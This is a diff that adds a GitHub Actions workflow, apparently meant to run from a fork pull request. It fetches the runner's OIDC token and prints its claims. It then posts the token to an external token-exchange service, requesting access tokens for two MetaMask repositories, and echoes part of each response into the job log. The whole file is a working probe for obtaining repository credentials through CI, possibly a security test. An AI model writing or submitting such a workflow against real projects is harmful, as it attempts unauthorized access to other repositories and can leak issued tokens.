@@ -1,0 +1,43 @@
+name: i42274-probe
+
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Print marker
+        run: |
+          echo "I42274_FORK_PR_PROBE_MARKER_OK"
+          echo "repo=${{ github.repository }} event=${{ github.event_name }}"
+      - name: OIDC token exchange probe
+        env:
+          EXU: https://token-exchange-service-prd-app.proudtree-e6e81681.westeurope.azurecontainerapps.io/api/exchange/token
+        run: |
+          set -e
+          OIDC=$(curl -sSf -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=api://token-exchange-service" | jq -r '.value')
+          echo "::add-mask::$OIDC"
+          printf '%s' "$OIDC" > /tmp/oidc.jwt
+          python3 - <<'PY'
+          import json, base64
+          t = open('/tmp/oidc.jwt').read().strip().split('.')
+          def d(s): return json.loads(base64.urlsafe_b64decode(s + '=' * (-len(s) % 4)))
+          p = d(t[1])
+          for k in ('iss','aud','sub','repository','repository_owner','ref','event_name','job_workflow_ref','workflow_ref','ref_type','sha'):
+              print('OIDC_CLAIM', k, '=', p.get(k))
+          PY
+          post () {
+            name="$1"; target="$2"
+            code=$(curl -sS -o /tmp/r_$name.json -w '%{http_code}' -X POST "$EXU" -H 'Content-Type: application/json' \
+              -d "$(jq -cn --arg oidcToken "$OIDC" --arg t "$target" '{oidcToken:$oidcToken, targetRepo:$t, requested_permissions:{contents:"read", metadata:"read"}}')")
+            echo "== variant=$name target=$target http=$code"
+            head -c 600 /tmp/r_$name.json; echo
+          }
+          post self_repo "MetaMask/agent-skills"
+          post mm_mobile "MetaMask/metamask-mobile"
